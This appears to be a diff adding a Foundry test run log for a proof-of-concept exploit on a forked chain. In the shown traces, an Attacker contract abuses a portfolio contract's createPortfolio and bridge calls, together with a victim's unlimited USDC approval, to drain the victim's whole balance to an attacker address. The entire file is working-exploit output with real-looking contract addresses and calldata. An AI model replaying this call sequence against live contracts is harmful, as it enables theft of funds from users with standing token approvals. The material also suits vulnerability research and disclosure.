@@ -1,0 +1,109 @@
+Compiling 1 files with Solc 0.8.19
+Solc 0.8.19 finished in 114.58ms
+Compiler run successful!
+
+Ran 1 test for test/LivePicnic.t.sol:LivePicnicTest
+[PASS] testLiveExploitAtFreshPin() (gas: 1507026)
+Logs:
+  pinned_block: 99926447
+  victim_usdc_before: 667728
+  allowance_before: 115792089237316195423570985008687907853269984665640564039457584007913120079935
+  nft_owner_after: 0x15306610741d09355F6D6F68a963b40CF7580e10
+  victim_usdc_after: 0
+  attacker_usdc_after: 667061
+  fee_to_protocol: 667
+  wallet_usdc_after: 0
+
+Traces:
+  [1571201] LivePicnicTest::testLiveExploitAtFreshPin()
+    ├─ emit log_named_uint(key: "pinned_block", val: 99926447 [9.992e7])
+    ├─ [9750] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::balanceOf(0x15306610741d09355F6D6F68a963b40CF7580e10) [staticcall]
+    │   ├─ [2553] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::balanceOf(0x15306610741d09355F6D6F68a963b40CF7580e10) [delegatecall]
+    │   │   └─ ← [Return] 667728 [6.677e5]
+    │   └─ ← [Return] 667728 [6.677e5]
+    ├─ [9859] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::allowance(0x15306610741d09355F6D6F68a963b40CF7580e10, 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b) [staticcall]
+    │   ├─ [2659] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::allowance(0x15306610741d09355F6D6F68a963b40CF7580e10, 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b) [delegatecall]
+    │   │   └─ ← [Return] 115792089237316195423570985008687907853269984665640564039457584007913120079935 [1.157e77]
+    │   └─ ← [Return] 115792089237316195423570985008687907853269984665640564039457584007913120079935 [1.157e77]
+    ├─ emit log_named_uint(key: "victim_usdc_before", val: 667728 [6.677e5])
+    ├─ emit log_named_uint(key: "allowance_before", val: 115792089237316195423570985008687907853269984665640564039457584007913120079935 [1.157e77])
+    ├─ [799749] → new Attacker@0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f
+    │   └─ ← [Return] 3446 bytes of code
+    ├─ [276267] → new SweepBridge@0x2e234DAe75C793f67A35089C9d99245E1C58470b
+    │   └─ ← [Return] 1036 bytes of code
+    ├─ [2361] 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b::tokenCounter() [staticcall]
+    │   └─ ← [Return] 15056 [1.505e4]
+    ├─ [320879] Attacker::attack(0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359, 667728 [6.677e5], SweepBridge: [0x2e234DAe75C793f67A35089C9d99245E1C58470b], 0x00000000000000000000000000000000000A11cE)
+    │   ├─ [267995] 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b::createPortfolio(TokenData({ tokens: [0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359], amounts: [667728 [6.677e5]] }), [0x2e234DAe75C793f67A35089C9d99245E1C58470b], [0xb8dc491b0000000000000000000000003c499c542cef5e3811e1192ce70d8cc03d5c335900000000000000000000000000000000000000000000000000000000000a11ce])
+    │   │   ├─ [9031] → new <unknown>@0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717
+    │   │   │   └─ ← [Return] 45 bytes of code
+    │   │   ├─ emit Transfer(from: 0x0000000000000000000000000000000000000000, to: Attacker: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], value: 15056 [1.505e4])
+    │   │   ├─ [33427] Attacker::onERC721Received(Attacker: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 0x0000000000000000000000000000000000000000, 15056 [1.505e4], 0x)
+    │   │   │   ├─ [30936] 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b::transferFrom(Attacker: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], 0x15306610741d09355F6D6F68a963b40CF7580e10, 15056 [1.505e4])
+    │   │   │   │   ├─ emit Approval(owner: Attacker: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], spender: 0x0000000000000000000000000000000000000000, value: 15056 [1.505e4])
+    │   │   │   │   ├─ emit Transfer(from: Attacker: [0x5615dEB798BB3E4dFa0139dFa1b3D433Cc23b72f], to: 0x15306610741d09355F6D6F68a963b40CF7580e10, value: 15056 [1.505e4])
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   └─ ← [Return] 0x150b7a02
+    │   │   ├─ emit DEFIBASKET_CREATE(: 15056 [1.505e4], : 0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717)
+    │   │   ├─ [0] 0x13BE18cEe264d1bda8eD618A4b5d836Ceca871Ea::fallback()
+    │   │   │   └─ ← [Stop]
+    │   │   ├─ [4041] 0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717::fallback()
+    │   │   │   ├─ [1384] 0x2b0C8762904Fcce8112492A2d21DDC39e8Bb5234::fallback() [delegatecall]
+    │   │   │   │   ├─ emit Received(from: 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b, amount: 0)
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   └─ ← [Return]
+    │   │   ├─ [31328] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::transferFrom(0x15306610741d09355F6D6F68a963b40CF7580e10, 0x13BE18cEe264d1bda8eD618A4b5d836Ceca871Ea, 667)
+    │   │   │   ├─ [24154] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::transferFrom(0x15306610741d09355F6D6F68a963b40CF7580e10, 0x13BE18cEe264d1bda8eD618A4b5d836Ceca871Ea, 667) [delegatecall]
+    │   │   │   │   ├─ emit Transfer(from: 0x15306610741d09355F6D6F68a963b40CF7580e10, to: 0x13BE18cEe264d1bda8eD618A4b5d836Ceca871Ea, amount: 667)
+    │   │   │   │   └─ ← [Return] true
+    │   │   │   └─ ← [Return] true
+    │   │   ├─ [28328] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::transferFrom(0x15306610741d09355F6D6F68a963b40CF7580e10, 0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717, 667061 [6.67e5])
+    │   │   │   ├─ [27654] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::transferFrom(0x15306610741d09355F6D6F68a963b40CF7580e10, 0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717, 667061 [6.67e5]) [delegatecall]
+    │   │   │   │   ├─ emit Transfer(from: 0x15306610741d09355F6D6F68a963b40CF7580e10, to: 0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717, amount: 667061 [6.67e5])
+    │   │   │   │   └─ ← [Return] true
+    │   │   │   └─ ← [Return] true
+    │   │   ├─ [35136] 0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717::useBridges([0x2e234DAe75C793f67A35089C9d99245E1C58470b], [0xb8dc491b0000000000000000000000003c499c542cef5e3811e1192ce70d8cc03d5c335900000000000000000000000000000000000000000000000000000000000a11ce])
+    │   │   │   ├─ [34913] 0x2b0C8762904Fcce8112492A2d21DDC39e8Bb5234::useBridges([0x2e234DAe75C793f67A35089C9d99245E1C58470b], [0xb8dc491b0000000000000000000000003c499c542cef5e3811e1192ce70d8cc03d5c335900000000000000000000000000000000000000000000000000000000000a11ce]) [delegatecall]
+    │   │   │   │   ├─ [30705] SweepBridge::sweep(0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359, 0x00000000000000000000000000000000000A11cE) [delegatecall]
+    │   │   │   │   │   ├─ [1250] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::balanceOf(0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717) [staticcall]
+    │   │   │   │   │   │   ├─ [553] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::balanceOf(0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717) [delegatecall]
+    │   │   │   │   │   │   │   └─ ← [Return] 667061 [6.67e5]
+    │   │   │   │   │   │   └─ ← [Return] 667061 [6.67e5]
+    │   │   │   │   │   ├─ [27263] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::transfer(0x00000000000000000000000000000000000A11cE, 667061 [6.67e5])
+    │   │   │   │   │   │   ├─ [26563] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::transfer(0x00000000000000000000000000000000000A11cE, 667061 [6.67e5]) [delegatecall]
+    │   │   │   │   │   │   │   ├─ emit Transfer(from: 0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717, to: 0x00000000000000000000000000000000000A11cE, amount: 667061 [6.67e5])
+    │   │   │   │   │   │   │   └─ ← [Return] true
+    │   │   │   │   │   │   └─ ← [Return] true
+    │   │   │   │   │   └─ ← [Stop]
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   └─ ← [Return]
+    │   │   └─ ← [Stop]
+    │   └─ ← [Stop]
+    ├─ [9750] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::balanceOf(0x00000000000000000000000000000000000A11cE) [staticcall]
+    │   ├─ [2553] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::balanceOf(0x00000000000000000000000000000000000A11cE) [delegatecall]
+    │   │   └─ ← [Return] 667061 [6.67e5]
+    │   └─ ← [Return] 667061 [6.67e5]
+    ├─ [9750] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::balanceOf(0x15306610741d09355F6D6F68a963b40CF7580e10) [staticcall]
+    │   ├─ [2553] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::balanceOf(0x15306610741d09355F6D6F68a963b40CF7580e10) [delegatecall]
+    │   │   └─ ← [Return] 0
+    │   └─ ← [Return] 0
+    ├─ [2602] 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b::ownerOf(15056 [1.505e4]) [staticcall]
+    │   └─ ← [Return] 0x15306610741d09355F6D6F68a963b40CF7580e10
+    ├─ emit log_named_address(key: "nft_owner_after", val: 0x15306610741d09355F6D6F68a963b40CF7580e10)
+    ├─ emit log_named_uint(key: "victim_usdc_after", val: 0)
+    ├─ emit log_named_uint(key: "attacker_usdc_after", val: 667061 [6.67e5])
+    ├─ emit log_named_uint(key: "fee_to_protocol", val: 667)
+    ├─ [2565] 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b::walletOf(15056 [1.505e4]) [staticcall]
+    │   └─ ← [Return] 0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717
+    ├─ [9750] 0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359::balanceOf(0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717) [staticcall]
+    │   ├─ [2553] 0x235AE97b28466Db30469b89A9fe4cFf0659f82Cb::balanceOf(0x14DF97a5642B698C97D40B0Dd3b2f8091EFCB717) [delegatecall]
+    │   │   └─ ← [Return] 0
+    │   └─ ← [Return] 0
+    ├─ emit log_named_uint(key: "wallet_usdc_after", val: 0)
+    ├─ [2602] 0xee13C86EE4eb1EC3a05E2cc3AB70576F31666b3b::ownerOf(15056 [1.505e4]) [staticcall]
+    │   └─ ← [Return] 0x15306610741d09355F6D6F68a963b40CF7580e10
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 6.25s (4.72s CPU time)
+
+Ran 1 test suite in 6.37s (6.25s CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
